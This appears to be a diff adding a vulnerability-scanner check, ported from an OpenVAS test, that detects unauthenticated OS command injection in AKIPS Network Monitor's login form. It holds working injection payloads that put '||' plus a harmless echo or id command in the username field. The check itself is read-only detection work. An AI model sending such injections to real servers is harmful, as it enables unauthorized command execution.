@@ -1,0 +1,99 @@
+# AKIPS Network Monitor 15.37 - 16.5 — unauthenticated OS command injection through the login username (no CVE)
+#
+# The login handler of the monitor passes the username form field to a shell, so a username starting with
+# "||" runs the command that follows with the web server's rights and the output is returned in the page.
+# The reference check posts "username=|| id" and looks for the id output.
+#
+# Detection (QoD 97): POST / with username=|| echo NOCTIS$((a-b)) (two random operands). If that gives no
+# proof, a second request uses `expr a - b` in backticks (shells without $((...))). The request never carries
+# the difference, so a page that reflects the form cannot match; only a shell that ran the command prints it.
+# Read-only: nothing is written.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_akips_network_monitor_rce_03_16.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.105579).
+uid: 59710056-966f-4203-8169-403b67482c6e
+name: "AKIPS Network Monitor login username OS command injection"
+description: |
+  AKIPS Network Monitor 15.37 through 16.5 passes the username of its login form to a shell. The check posts a
+  username that starts with the shell operator "||" followed by a command printing NOCTIS and the difference
+  of two random numbers, computed with shell arithmetic (and, when that gives no proof, with expr). The finding
+  fires only when the computed value comes back in the page, which proves the server ran the command; a page
+  that echoes the form cannot contain it. Nothing is written on the target.
+cves: []
+severity: high
+category: rce
+confidence_base: 0.30
+tags: [akips, network-monitor, rce, command-injection, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.akips.com/"
+  # OpenVAS/Greenbone NASL 2016/gb_akips_network_monitor_rce_03_16.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      #{ a: "" + a, b: "" + b, marker: "NOCTIS" + (a - b) }
+
+  - id: probe-arith
+    action: http_request
+    port: "{{port}}"
+    method: POST
+    path: "/"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "username=%7C%7C+echo+NOCTIS%24%28%28{{p.a}}-{{p.b}}%29%29&password="
+    tls_insecure: true
+    follow_redirects: false
+    store_as: r1
+
+  - id: probe-expr
+    action: http_request
+    port: "{{port}}"
+    method: POST
+    path: "/"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "username=%7C%7C+echo+NOCTIS%60expr+{{p.a}}+-+{{p.b}}%60&password="
+    tls_insecure: true
+    follow_redirects: false
+    condition: 'type_of(r1.body) == "string" && stridx(r1.body, p.marker) < 0'
+    store_as: r2
+
+  - id: verdict
+    action: script
+    store_as: ok
+    code: |
+      if type_of(r1.body) == "string" && stridx(r1.body, p.marker) >= 0 { #{ hit: true, via: "arithmetic", body: r1.body } }
+      else if type_of(r2.body) == "string" && stridx(r2.body, p.marker) >= 0 { #{ hit: true, via: "expr", body: r2.body } }
+      else { #{ hit: false, via: "", body: "" } }
+
+  - id: report
+    action: match
+    source: ok.body
+    pattern: "NOCTIS[0-9]{6}"
+    condition: "ok.hit == true"
+    on_match:
+      finding:
+        title: "AKIPS Network Monitor login username OS command injection"
+        description: "The login form passed the username to a shell: the injected command printed the computed marker {{p.marker}}."
+        remediation: "Upgrade AKIPS Network Monitor to a release after 16.5 and restrict the web interface to administrators."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST / with username=|| echo NOCTIS(a-b) (operands {{p.a}}, {{p.b}}) returned the shell-computed marker {{p.marker}} ({{ok.via}}) at {{target_host}}:{{port}}"
+      stop: true
